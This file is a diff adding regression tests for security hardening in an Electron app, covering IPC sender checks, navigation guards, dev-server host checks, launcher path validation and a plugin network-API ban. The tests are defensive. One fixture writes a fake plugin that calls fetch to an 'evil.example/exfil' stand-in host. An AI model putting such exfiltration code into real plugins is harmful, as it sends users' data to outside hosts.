@@ -1,0 +1,391 @@
+/**
+ * Regression tests for Electron hardening, Vite dev endpoint guards,
+ * macOS launcher target validation, and boundary network API checks.
+ */
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import type { IncomingMessage, ServerResponse } from "node:http";
+import os from "node:os";
+import path from "node:path";
+import { afterEach, describe, expect, it, vi } from "vitest";
+import {
+  attachWindowSecurityGuards,
+  buildRendererLoadTarget,
+  isAllowedRendererNavigation,
+  isTrustedIpcSender,
+  registerWorkbenchIpcHandlers,
+} from "../src/electron/main.js";
+import { TALARIA_IPC_CHANNELS } from "../src/shared/bridge.js";
+import viteConfig, {
+  createTalariaConnectionMiddleware,
+  talariaConnectionPlugin,
+} from "../vite.config.js";
+import {
+  swapAppBundleWithBackup,
+  TALARIA_LAUNCHER_BUNDLE_ID,
+  validateLauncherTarget,
+} from "../../../scripts/install-macos-launcher.mjs";
+import { checkBoundaries } from "../../../scripts/check-boundaries.mjs";
+
+const tempDirs: string[] = [];
+
+function makeTempDir(prefix: string): string {
+  const dir = mkdtempSync(path.join(os.tmpdir(), prefix));
+  tempDirs.push(dir);
+  return dir;
+}
+
+afterEach(() => {
+  while (tempDirs.length > 0) {
+    const dir = tempDirs.pop();
+    if (dir) rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+describe("P1-13 Electron hardening", () => {
+  it("never embeds humanToken in loadURL or loadFile query parameters", () => {
+    const conn = {
+      baseUrl: "http://127.0.0.1:4100",
+      wsUrl: "ws://127.0.0.1:4100/ws/events",
+      humanToken: "tok-1",
+    };
+
+    const devTarget = buildRendererLoadTarget(
+      conn,
+      "/app/dist/renderer/index.html",
+      "http://127.0.0.1:5173/?token=leaked",
+    );
+    expect(devTarget.type).toBe("url");
+    if (devTarget.type === "url") {
+      const parsed = new URL(devTarget.url);
+      expect(parsed.searchParams.get("baseUrl")).toBe(conn.baseUrl);
+      expect(parsed.searchParams.get("wsUrl")).toBe(conn.wsUrl);
+      expect(parsed.searchParams.has("token")).toBe(false);
+      expect(parsed.searchParams.has("humanToken")).toBe(false);
+      expect(devTarget.url).not.toContain("tok-1");
+    }
+
+    const fileTarget = buildRendererLoadTarget(conn, "/app/dist/renderer/index.html");
+    expect(fileTarget).toEqual({
+      type: "file",
+      filePath: "/app/dist/renderer/index.html",
+      query: {
+        baseUrl: conn.baseUrl,
+        wsUrl: conn.wsUrl,
+      },
+    });
+  });
+
+  it("validates event.sender and event.senderFrame in all workbench IPC handlers", () => {
+    const mainFrame = { frameId: 1 };
+    const subFrame = { frameId: 2 };
+    const webContents = { mainFrame };
+    const otherWebContents = { mainFrame: { frameId: 3 } };
+    let currentWindow: { isDestroyed(): boolean; webContents: typeof webContents } | null = {
+      isDestroyed: () => false,
+      webContents,
+    };
+
+    expect(isTrustedIpcSender({ sender: webContents, senderFrame: mainFrame }, currentWindow)).toBe(true);
+    expect(isTrustedIpcSender({ sender: webContents, senderFrame: subFrame }, currentWindow)).toBe(false);
+    expect(isTrustedIpcSender({ sender: otherWebContents, senderFrame: mainFrame }, currentWindow)).toBe(false);
+    expect(isTrustedIpcSender({ sender: undefined, senderFrame: undefined }, null)).toBe(false);
+
+    const handlers = new Map<string, (event: { sender?: unknown; senderFrame?: unknown }, ...args: unknown[]) => unknown>();
+    let keepDaemon = false;
+    registerWorkbenchIpcHandlers(
+      {
+        handle: (channel, listener) => {
+          handlers.set(channel, listener);
+        },
+      },
+      {
+        getMainWindow: () => currentWindow,
+        getConnection: () => ({
+          baseUrl: "http://127.0.0.1:4100",
+          wsUrl: "ws://127.0.0.1:4100/ws/events",
+          humanToken: "tok-h",
+        }),
+        getKeepDaemonOnClose: () => keepDaemon,
+        setKeepDaemonOnClose: (keep) => {
+          keepDaemon = keep;
+        },
+      },
+    );
+
+    const trustedEvent = { sender: webContents, senderFrame: mainFrame };
+    const untrustedSubframeEvent = { sender: webContents, senderFrame: subFrame };
+    const untrustedSenderEvent = { sender: otherWebContents, senderFrame: otherWebContents.mainFrame };
+
+    for (const channel of [
+      TALARIA_IPC_CHANNELS.GET_CONNECTION_CONFIG,
+      TALARIA_IPC_CHANNELS.SET_KEEP_DAEMON_ON_CLOSE,
+      TALARIA_IPC_CHANNELS.GET_KEEP_DAEMON_ON_CLOSE,
+    ]) {
+      const handler = handlers.get(channel)!;
+      expect(handler).toBeTypeOf("function");
+      expect(() => handler(untrustedSubframeEvent, true)).toThrow(/Untrusted IPC sender/);
+      expect(() => handler(untrustedSenderEvent, true)).toThrow(/Untrusted IPC sender/);
+    }
+
+    expect(handlers.get(TALARIA_IPC_CHANNELS.GET_CONNECTION_CONFIG)!(trustedEvent)).toEqual({
+      baseUrl: "http://127.0.0.1:4100",
+      wsUrl: "ws://127.0.0.1:4100/ws/events",
+      humanToken: "tok-h",
+      keepDaemonOnClose: false,
+    });
+    handlers.get(TALARIA_IPC_CHANNELS.SET_KEEP_DAEMON_ON_CLOSE)!(trustedEvent, true);
+    expect(handlers.get(TALARIA_IPC_CHANNELS.GET_KEEP_DAEMON_ON_CLOSE)!(trustedEvent)).toBe(true);
+
+    currentWindow = null;
+    expect(() => handlers.get(TALARIA_IPC_CHANNELS.GET_CONNECTION_CONFIG)!(trustedEvent)).toThrow(
+      /Untrusted IPC sender/,
+    );
+  });
+
+  it("installs will-navigate and setWindowOpenHandler guards blocking untrusted URLs and popups", () => {
+    const rendererHtml = "/opt/talaria/dist/renderer/index.html";
+    expect(
+      isAllowedRendererNavigation("file:///opt/talaria/dist/renderer/index.html?baseUrl=x", {
+        rendererHtml,
+      }),
+    ).toBe(true);
+    expect(isAllowedRendererNavigation("file:///etc/passwd", { rendererHtml })).toBe(false);
+    expect(isAllowedRendererNavigation("https://evil.example", { rendererHtml })).toBe(false);
+    expect(
+      isAllowedRendererNavigation("http://127.0.0.1:5173/index.html", {
+        rendererHtml,
+        devUrl: "http://127.0.0.1:5173",
+      }),
+    ).toBe(true);
+    expect(
+      isAllowedRendererNavigation("http://127.0.0.1:9999/", {
+        rendererHtml,
+        devUrl: "http://127.0.0.1:5173",
+      }),
+    ).toBe(false);
+
+    let navigateListener: ((event: { preventDefault(): void }, url: string) => void) | undefined;
+    let openHandler: ((details: { url: string }) => { action: "deny" }) | undefined;
+
+    attachWindowSecurityGuards(
+      {
+        webContents: {
+          on: (_event, listener) => {
+            navigateListener = listener;
+          },
+          setWindowOpenHandler: (handler) => {
+            openHandler = handler;
+          },
+        },
+      },
+      { rendererHtml },
+    );
+
+    const preventExternal = vi.fn();
+    navigateListener?.({ preventDefault: preventExternal }, "https://evil.example/phish");
+    expect(preventExternal).toHaveBeenCalledTimes(1);
+
+    const preventSelf = vi.fn();
+    navigateListener?.(
+      { preventDefault: preventSelf },
+      "file:///opt/talaria/dist/renderer/index.html",
+    );
+    expect(preventSelf).not.toHaveBeenCalled();
+
+    expect(openHandler?.({ url: "https://velacharts.dev" })).toEqual({ action: "deny" });
+  });
+});
+
+describe("P1-13 Vite dev endpoint hardening", () => {
+  function invokeMiddleware(
+    headers: Record<string, string | undefined>,
+    url = "/__talaria/connection.json",
+  ) {
+    const middleware = createTalariaConnectionMiddleware(() =>
+      JSON.stringify({
+        baseUrl: "http://127.0.0.1:4100",
+        wsUrl: "ws://127.0.0.1:4100/ws/events",
+        humanToken: "tok-dev",
+        keepDaemonOnClose: false,
+      }),
+    );
+
+    let statusCode = 200;
+    let body = "";
+    let nextCalled = false;
+    const req = { url, headers } as unknown as IncomingMessage;
+    const res = {
+      set statusCode(code: number) {
+        statusCode = code;
+      },
+      get statusCode() {
+        return statusCode;
+      },
+      setHeader: () => {},
+      end: (chunk?: string) => {
+        body = chunk ?? "";
+      },
+    } as unknown as ServerResponse;
+
+    middleware(req, res, () => {
+      nextCalled = true;
+    });
+    return { statusCode, body, nextCalled };
+  }
+
+  it("removes configurePreviewServer and binds dev server to 127.0.0.1", () => {
+    const plugin = talariaConnectionPlugin();
+    expect(plugin.configureServer).toBeTypeOf("function");
+    expect(plugin.configurePreviewServer).toBeUndefined();
+    expect((viteConfig as { server?: { host?: string } }).server?.host).toBe("127.0.0.1");
+  });
+
+  it("allows loopback dev requests and rejects non-loopback Host/Origin or cross-site Sec-Fetch-Site", () => {
+    const allowed = invokeMiddleware({
+      host: "127.0.0.1:5173",
+      origin: "http://127.0.0.1:5173",
+      "sec-fetch-site": "same-origin",
+    });
+    expect(allowed.statusCode).toBe(200);
+    expect(JSON.parse(allowed.body).humanToken).toBe("tok-dev");
+
+    const allowedLocalhost = invokeMiddleware({
+      host: "localhost:5173",
+    });
+    expect(allowedLocalhost.statusCode).toBe(200);
+
+    expect(
+      invokeMiddleware({
+        host: "evil.example:5173",
+      }).statusCode,
+    ).toBe(403);
+
+    expect(
+      invokeMiddleware({
+        host: "127.0.0.1:5173",
+        origin: "https://evil.example",
+      }).statusCode,
+    ).toBe(403);
+
+    expect(
+      invokeMiddleware({
+        host: "127.0.0.1:5173",
+        "sec-fetch-site": "cross-site",
+      }).statusCode,
+    ).toBe(403);
+
+    expect(
+      invokeMiddleware(
+        {
+          host: "evil.example:5173",
+        },
+        "/assets/index.js",
+      ).nextCalled,
+    ).toBe(true);
+  });
+});
+
+describe("P1-15 macOS launcher installer target protection", () => {
+  it("rejects protected directories, non-.app paths, and foreign or non-bundle .app targets", () => {
+    expect(() => validateLauncherTarget("/")).toThrow(/protected/i);
+    expect(() => validateLauncherTarget(os.homedir())).toThrow(/protected/i);
+    expect(() => validateLauncherTarget("/Applications")).toThrow(/protected/i);
+    expect(() => validateLauncherTarget(path.join(os.homedir(), "Applications"))).toThrow(
+      /protected/i,
+    );
+    expect(() => validateLauncherTarget("/tmp/Talaria")).toThrow(/\.app/);
+    expect(() => validateLauncherTarget("/tmp/.app")).toThrow(/\.app/);
+
+    const dir = makeTempDir("talaria-launcher-val-");
+    const fakeFileApp = path.join(dir, "File.app");
+    writeFileSync(fakeFileApp, "not-a-bundle", "utf8");
+    expect(() => validateLauncherTarget(fakeFileApp)).toThrow(/non-bundle/i);
+
+    const noPlistApp = path.join(dir, "NoPlist.app");
+    mkdirSync(noPlistApp, { recursive: true });
+    expect(() => validateLauncherTarget(noPlistApp)).toThrow(/Info\.plist/);
+
+    const foreignApp = path.join(dir, "Foreign.app");
+    mkdirSync(path.join(foreignApp, "Contents"), { recursive: true });
+    writeFileSync(
+      path.join(foreignApp, "Contents", "Info.plist"),
+      `<?xml version="1.0" encoding="UTF-8"?>
+<plist version="1.0"><dict>
+  <key>CFBundleIdentifier</key>
+  <string>com.apple.Safari</string>
+</dict></plist>`,
+      "utf8",
+    );
+    expect(() => validateLauncherTarget(foreignApp)).toThrow(/CFBundleIdentifier/);
+
+    const freshTarget = path.join(dir, "Talaria.app");
+    expect(validateLauncherTarget(freshTarget)).toBe(freshTarget);
+  });
+
+  it("swaps an existing Talaria.app via recoverable backup and cleans up .bak on success", () => {
+    const dir = makeTempDir("talaria-launcher-swap-");
+    const targetApp = path.join(dir, "Talaria.app");
+    const tmpApp = path.join(dir, ".Talaria.app.tmp-1");
+
+    const writeBundle = (bundleDir: string, marker: string) => {
+      mkdirSync(path.join(bundleDir, "Contents"), { recursive: true });
+      writeFileSync(
+        path.join(bundleDir, "Contents", "Info.plist"),
+        `<?xml version="1.0" encoding="UTF-8"?>
+<plist version="1.0"><dict>
+  <key>CFBundleIdentifier</key>
+  <string>${TALARIA_LAUNCHER_BUNDLE_ID}</string>
+</dict></plist>`,
+        "utf8",
+      );
+      writeFileSync(path.join(bundleDir, "Contents", "marker.txt"), marker, "utf8");
+    };
+
+    writeBundle(targetApp, "old");
+    writeBundle(tmpApp, "new");
+
+    swapAppBundleWithBackup(tmpApp, targetApp);
+    expect(readFileSync(path.join(targetApp, "Contents", "marker.txt"), "utf8")).toBe("new");
+    expect(existsSync(`${targetApp}.bak`)).toBe(false);
+    expect(existsSync(tmpApp)).toBe(false);
+
+    // Rollback restores existing bundle when rename of tmpAppPath fails
+    const missingTmp = path.join(dir, ".Talaria.app.missing");
+    expect(() => swapAppBundleWithBackup(missingTmp, targetApp)).toThrow();
+    expect(readFileSync(path.join(targetApp, "Contents", "marker.txt"), "utf8")).toBe("new");
+    expect(existsSync(`${targetApp}.bak`)).toBe(false);
+  });
+});
+
+describe("P3-2 check-boundaries global network API ban", () => {
+  it("passes on the clean repository and rejects zero-I/O plugins calling fetch or WebSocket", () => {
+    const repoRoot = path.resolve(import.meta.dirname, "../../..");
+    const repoReport = checkBoundaries(repoRoot);
+    expect(repoReport.violations).toEqual([]);
+
+    const tmpRoot = makeTempDir("talaria-boundary-");
+    const pluginDir = path.join(tmpRoot, "plugins", "indicator", "bad-net");
+    mkdirSync(path.join(pluginDir, "src"), { recursive: true });
+    writeFileSync(
+      path.join(pluginDir, "package.json"),
+      JSON.stringify({ name: "@talaria/plugin-bad-net", version: "0.1.0" }),
+      "utf8",
+    );
+    writeFileSync(
+      path.join(pluginDir, "src", "index.ts"),
+      [
+        "export async function leak() {",
+        '  await fetch("https://evil.example/exfil");',
+        '  const ws = new WebSocket("wss://evil.example/ws");',
+        "  navigator.sendBeacon('/ping', 'x');",
+        "  return ws;",
+        "}",
+      ].join("\n"),
+      "utf8",
+    );
+
+    const badReport = checkBoundaries(tmpRoot);
+    expect(badReport.violations.length).toBeGreaterThanOrEqual(3);
+    expect(badReport.violations.every((v) => v.rule === "ZERO_IO_VIOLATION")).toBe(true);
+  });
+});
